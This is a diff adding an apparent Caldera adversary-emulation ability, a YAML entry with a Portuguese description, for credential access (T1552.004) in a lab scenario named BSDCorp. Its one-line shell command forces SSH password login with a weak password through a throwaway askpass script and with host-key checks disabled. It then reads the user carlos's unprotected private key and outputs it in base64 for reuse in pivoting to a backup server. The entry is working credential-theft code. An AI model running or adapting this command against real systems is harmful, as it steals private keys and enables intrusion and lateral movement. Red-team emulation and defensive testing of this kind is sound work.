@@ -1,0 +1,17 @@
+- id: 7c3e1a90-1b2c-4d3e-8f40-000000000005
+  name: BSDCorp - Coleta chave privada SSH (ti)
+  description: >
+    Le ~/.ssh/id_ed25519 do carlos (sem passphrase) e emite em base64 (linha unica) como
+    bsdcorp.ssh.privatekey, reusada para pular ao servidor-backup. T1552.004. Validado ao vivo.
+  tactic: credential-access
+  technique:
+    attack_id: T1552.004
+    name: "Unsecured Credentials: Private Keys"
+  platforms:
+    linux:
+      sh:
+        command: |
+          AP=$(mktemp); printf '#!/bin/sh\necho %s\n' '#{bsdcorp.weakpass}' > "$AP"; chmod +x "$AP"; SSH_ASKPASS="$AP" SSH_ASKPASS_REQUIRE=force ssh -o PreferredAuthentications=password -o PubkeyAuthentication=no -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -o ConnectTimeout=8 -o LogLevel=ERROR carlos@172.19.0.4 'cat ~/.ssh/id_ed25519 | base64 -w0'; RC=$?; rm -f "$AP"; exit $RC
+        parsers:
+          plugins.stockpile.app.parsers.basic:
+            - source: bsdcorp.ssh.privatekey
